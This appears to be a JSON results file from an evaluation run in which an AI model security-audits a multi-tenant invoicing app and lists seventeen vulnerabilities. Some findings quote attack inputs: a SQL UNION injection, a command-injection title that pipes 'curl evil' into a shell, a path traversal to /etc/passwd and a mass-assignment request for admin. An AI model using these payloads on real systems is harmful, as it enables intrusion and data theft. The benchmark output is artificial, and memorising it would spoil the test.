@@ -1,0 +1,170 @@
+{
+  "arm": "dev-lead",
+  "trial": 2,
+  "ranAt": "2026-12-21T16:13:40.201Z",
+  "exitCode": 0,
+  "models": [
+    "claude-opus-5-5"
+  ],
+  "costUsd": 0.3362136,
+  "durationMs": 55474,
+  "turns": 6,
+  "isError": false,
+  "findings": [
+    {
+      "file": "src/routes/invoices.js",
+      "line": 28,
+      "cwe": 89,
+      "severity": "CRITICAL",
+      "title": "SQL injection in invoice search",
+      "description": "req.query.q is concatenated directly into the SQL string passed to db.prepare. An attacker can inject e.g. `' UNION SELECT id,email,password_hash,role FROM users--` to read other tenants' invoices or every user's password hash.",
+      "asvs": "v5.0.0-1.2.4"
+    },
+    {
+      "file": "src/routes/files.js",
+      "line": 59,
+      "cwe": 78,
+      "severity": "CRITICAL",
+      "title": "OS command injection via PDF title",
+      "description": "req.body.title is interpolated into a shell command run by child_process.exec. A title such as `\"; curl evil|sh; \"` executes arbitrary commands as the server user.",
+      "asvs": "v5.0.0-1.2.5"
+    },
+    {
+      "file": "src/routes/admin.js",
+      "line": 16,
+      "cwe": 862,
+      "severity": "CRITICAL",
+      "title": "Role change endpoint lacks admin authorization",
+      "description": "POST /admin/users/:id/role only uses requireAuth, with no requireRole('admin') and no org_id scoping. Any authenticated user can promote themselves, or any user in any tenant, to admin.",
+      "asvs": "v5.0.0-8.2.1"
+    },
+    {
+      "file": "src/routes/users.js",
+      "line": 14,
+      "cwe": 915,
+      "severity": "CRITICAL",
+      "title": "Mass assignment of role and org_id on profile update",
+      "description": "Object.assign merges the entire request body into the user record, and role and org_id are then written back. A user can PATCH /users/me with {\"role\":\"admin\",\"org_id\":N} to become an admin or move into another tenant.",
+      "asvs": "v5.0.0-15.3.3"
+    },
+    {
+      "file": "src/routes/invoices.js",
+      "line": 39,
+      "cwe": 639,
+      "severity": "HIGH",
+      "title": "IDOR: invoice fetched without tenant check",
+      "description": "GET /invoices/:id selects by id only, without checking org_id. Any authenticated user can enumerate ids and read every organisation's invoices, including notes and payment data.",
+      "asvs": "v5.0.0-8.2.2"
+    },
+    {
+      "file": "src/routes/auth.js",
+      "line": 17,
+      "cwe": 639,
+      "severity": "HIGH",
+      "title": "Self-registration into arbitrary organisation",
+      "description": "The org_id of a new account comes from the client-supplied orgId with no invitation or ownership check. An attacker can register into any tenant and read or modify its invoices.",
+      "asvs": "v5.0.0-8.2.2"
+    },
+    {
+      "file": "src/routes/files.js",
+      "line": 47,
+      "cwe": 22,
+      "severity": "HIGH",
+      "title": "Path traversal in export download",
+      "description": "req.params.name is URL-decoded by Express and joined to EXPORT_DIR with no containment check, so a request like /files/exports/..%2F..%2Fetc%2Fpasswd lets res.sendFile read arbitrary files.",
+      "asvs": "v5.0.0-5.3.2"
+    },
+    {
+      "file": "src/routes/files.js",
+      "line": 46,
+      "cwe": 639,
+      "severity": "HIGH",
+      "title": "Exports served without ownership check",
+      "description": "Exported PDFs are named <invoiceId>.pdf and served to any authenticated user without checking that the invoice belongs to the caller's org. Cross-tenant invoice PDFs can be downloaded by guessing ids.",
+      "asvs": "v5.0.0-8.2.2"
+    },
+    {
+      "file": "src/routes/webhooks.js",
+      "line": 47,
+      "cwe": 918,
+      "severity": "HIGH",
+      "title": "Full-read SSRF in webhook test delivery",
+      "description": "The server fetches a user-supplied URL with no allowlist or private-address blocking and returns up to 2000 chars of the response body. This exposes internal services and cloud metadata endpoints (e.g. 169.254.169.254).",
+      "asvs": "v5.0.0-1.3.6"
+    },
+    {
+      "file": "src/auth.js",
+      "line": 9,
+      "cwe": 916,
+      "severity": "HIGH",
+      "title": "Passwords hashed with unsalted MD5",
+      "description": "Password hashes are a single unsalted MD5. If the database leaks (for example through the SQL injection above), most passwords can be cracked quickly with rainbow tables or a GPU.",
+      "asvs": "v5.0.0-11.4.2"
+    },
+    {
+      "file": "src/auth.js",
+      "line": 5,
+      "cwe": 798,
+      "severity": "HIGH",
+      "title": "Hardcoded fallback JWT signing secret",
+      "description": "If JWT_SECRET is unset, tokens are signed with the publicly known string 'ledgerly-dev-secret'. Anyone can then forge a token for any user id, including admins.",
+      "asvs": "v5.0.0-13.3.1"
+    },
+    {
+      "file": "src/routes/invoices.js",
+      "line": 60,
+      "cwe": 840,
+      "severity": "HIGH",
+      "title": "Refund amount not bounded",
+      "description": "The refund amount is only checked to be an integer. It can be negative or larger than paid_cents minus refunded_cents, so a user can over-refund or push refunded_cents negative. There is no transaction guarding concurrent refunds.",
+      "asvs": "v5.0.0-2.2.1"
+    },
+    {
+      "file": "src/routes/auth.js",
+      "line": 27,
+      "cwe": 532,
+      "severity": "MEDIUM",
+      "title": "Plaintext password logged on failed login",
+      "description": "Failed logins write the submitted password to the log. That captures real passwords from typos and from users who mistype their email, and anyone with log access can harvest them.",
+      "asvs": "v5.0.0-16.2.5"
+    },
+    {
+      "file": "src/routes/auth.js",
+      "line": 36,
+      "cwe": 601,
+      "severity": "MEDIUM",
+      "title": "Open redirect after login",
+      "description": "req.query.next is passed to res.redirect without validation, even though a POST_LOGIN_PATHS allowlist exists in the same file. Attackers can send victims from a legitimate login to a phishing site.",
+      "asvs": "v5.0.0-3.7.2"
+    },
+    {
+      "file": "src/server.js",
+      "line": 29,
+      "cwe": 79,
+      "severity": "MEDIUM",
+      "title": "Reflected XSS in 404 handler",
+      "description": "req.originalUrl is written unescaped into an HTML response. A crafted link with script markup in the path or query executes JavaScript in the victim's browser on the app origin.",
+      "asvs": "v5.0.0-1.2.1"
+    },
+    {
+      "file": "src/auth.js",
+      "line": 28,
+      "cwe": 347,
+      "severity": "MEDIUM",
+      "title": "JWT verification allows 'none' algorithm",
+      "description": "The algorithm allowlist passed to jwt.verify includes 'none'. If the library version or configuration accepts unsigned tokens, an attacker can forge tokens with no signature. Only HS256 should be allowed.",
+      "asvs": "v5.0.0-9.1.2"
+    },
+    {
+      "file": "src/routes/webhooks.js",
+      "line": 32,
+      "cwe": 294,
+      "severity": "MEDIUM",
+      "title": "PSP webhook replay not prevented",
+      "description": "The webhook_events table exists but event.id is never recorded or checked, and there is no timestamp check. A captured, validly signed payment.succeeded event can be replayed to inflate paid_cents and mark invoices paid.",
+      "asvs": null
+    }
+  ],
+  "resultText": "{\"findings\":[{\"file\":\"src/routes/invoices.js\",\"line\":28,\"cwe\":89,\"severity\":\"CRITICAL\",\"title\":\"SQL injection in invoice search\",\"description\":\"req.query.q is concatenated directly into the SQL string passed to db.prepare. An attacker can inject e.g. `' UNION SELECT id,email,password_hash,role FROM users--` to read other tenants' invoices or every user's password hash.\",\"asvs\":\"v5.0.0-1.2.4\"},{\"file\":\"src/routes/files.js\",\"line\":59,\"cwe\":78,\"severity\":\"CRITICAL\",\"title\":\"OS command injection via PDF title\",\"description\":\"req.body.title is interpolated into a shell command run by child_process.exec. A title such as `\\\"; curl evil|sh; \\\"` executes arbitrary commands as the server user.\",\"asvs\":\"v5.0.0-1.2.5\"},{\"file\":\"src/routes/admin.js\",\"line\":16,\"cwe\":862,\"severity\":\"CRITICAL\",\"title\":\"Role change endpoint lacks admin authorization\",\"description\":\"POST /admin/users/:id/role only uses requireAuth, with no requireRole('admin') and no org_id scoping. Any authenticated user can promote themselves, or any user in any tenant, to admin.\",\"asvs\":\"v5.0.0-8.2.1\"},{\"file\":\"src/routes/users.js\",\"line\":14,\"cwe\":915,\"severity\":\"CRITICAL\",\"title\":\"Mass assignment of role and org_id on profile update\",\"description\":\"Object.assign merges the entire request body into the user record, and role and org_id are then written back. A user can PATCH /users/me with {\\\"role\\\":\\\"admin\\\",\\\"org_id\\\":N} to become an admin or move into another tenant.\",\"asvs\":\"v5.0.0-15.3.3\"},{\"file\":\"src/routes/invoices.js\",\"line\":39,\"cwe\":639,\"severity\":\"HIGH\",\"title\":\"IDOR: invoice fetched without tenant check\",\"description\":\"GET /invoices/:id selects by id only, without checking org_id. Any authenticated user can enumerate ids and read every organisation's invoices, including notes and payment data.\",\"asvs\":\"v5.0.0-8.2.2\"},{\"file\":\"src/routes/auth.js\",\"line\":17,\"cwe\":639,\"severity\":\"HIGH\",\"title\":\"Self-registration into arbitrary organisation\",\"description\":\"The org_id of a new account comes from the client-supplied orgId with no invitation or ownership check. An attacker can register into any tenant and read or modify its invoices.\",\"asvs\":\"v5.0.0-8.2.2\"},{\"file\":\"src/routes/files.js\",\"line\":47,\"cwe\":22,\"severity\":\"HIGH\",\"title\":\"Path traversal in export download\",\"description\":\"req.params.name is URL-decoded by Express and joined to EXPORT_DIR with no containment check, so a request like /files/exports/..%2F..%2Fetc%2Fpasswd lets res.sendFile read arbitrary files.\",\"asvs\":\"v5.0.0-5.3.2\"},{\"file\":\"src/routes/files.js\",\"line\":46,\"cwe\":639,\"severity\":\"HIGH\",\"title\":\"Exports served without ownership check\",\"description\":\"Exported PDFs are named <invoiceId>.pdf and served to any authenticated user without checking that the invoice belongs to the caller's org. Cross-tenant invoice PDFs can be downloaded by guessing ids.\",\"asvs\":\"v5.0.0-8.2.2\"},{\"file\":\"src/routes/webhooks.js\",\"line\":47,\"cwe\":918,\"severity\":\"HIGH\",\"title\":\"Full-read SSRF in webhook test delivery\",\"description\":\"The server fetches a user-supplied URL with no allowlist or private-address blocking and returns up to 2000 chars of the response body. This exposes internal services and cloud metadata endpoints (e.g. 169.254.169.254).\",\"asvs\":\"v5.0.0-1.3.6\"},{\"file\":\"src/auth.js\",\"line\":9,\"cwe\":916,\"severity\":\"HIGH\",\"title\":\"Passwords hashed with unsalted MD5\",\"description\":\"Password hashes are a single unsalted MD5. If the database leaks (for example through the SQL injection above), most passwords can be cracked quickly with rainbow tables or a GPU.\",\"asvs\":\"v5.0.0-11.4.2\"},{\"file\":\"src/auth.js\",\"line\":5,\"cwe\":798,\"severity\":\"HIGH\",\"title\":\"Hardcoded fallback JWT signing secret\",\"description\":\"If JWT_SECRET is unset, tokens are signed with the publicly known string 'ledgerly-dev-secret'. Anyone can then forge a token for any user id, including admins.\",\"asvs\":\"v5.0.0-13.3.1\"},{\"file\":\"src/routes/invoices.js\",\"line\":60,\"cwe\":840,\"severity\":\"HIGH\",\"title\":\"Refund amount not bounded\",\"description\":\"The refund amount is only checked to be an integer. It can be negative or larger than paid_cents minus refunded_cents, so a user can over-refund or push refunded_cents negative. There is no transaction guarding concurrent refunds.\",\"asvs\":\"v5.0.0-2.2.1\"},{\"file\":\"src/routes/auth.js\",\"line\":27,\"cwe\":532,\"severity\":\"MEDIUM\",\"title\":\"Plaintext password logged on failed login\",\"description\":\"Failed logins write the submitted password to the log. That captures real passwords from typos and from users who mistype their email, and anyone with log access can harvest them.\",\"asvs\":\"v5.0.0-16.2.5\"},{\"file\":\"src/routes/auth.js\",\"line\":36,\"cwe\":601,\"severity\":\"MEDIUM\",\"title\":\"Open redirect after login\",\"description\":\"req.query.next is passed to res.redirect without validation, even though a POST_LOGIN_PATHS allowlist exists in the same file. Attackers can send victims from a legitimate login to a phishing site.\",\"asvs\":\"v5.0.0-3.7.2\"},{\"file\":\"src/server.js\",\"line\":29,\"cwe\":79,\"severity\":\"MEDIUM\",\"title\":\"Reflected XSS in 404 handler\",\"description\":\"req.originalUrl is written unescaped into an HTML response. A crafted link with script markup in the path or query executes JavaScript in the victim's browser on the app origin.\",\"asvs\":\"v5.0.0-1.2.1\"},{\"file\":\"src/auth.js\",\"line\":28,\"cwe\":347,\"severity\":\"MEDIUM\",\"title\":\"JWT verification allows 'none' algorithm\",\"description\":\"The algorithm allowlist passed to jwt.verify includes 'none'. If the library version or configuration accepts unsigned tokens, an attacker can forge tokens with no signature. Only HS256 should be allowed.\",\"asvs\":\"v5.0.0-9.1.2\"},{\"file\":\"src/routes/webhooks.js\",\"line\":32,\"cwe\":294,\"severity\":\"MEDIUM\",\"title\":\"PSP webhook replay not prevented\",\"description\":\"The webhook_events table exists but event.id is never recorded or checked, and there is no timestamp check. A captured, validly signed payment.succeeded event can be replayed to inflate paid_cents and mark invoices paid.\",\"asvs\":null}]}",
+  "stderr": ""
+}
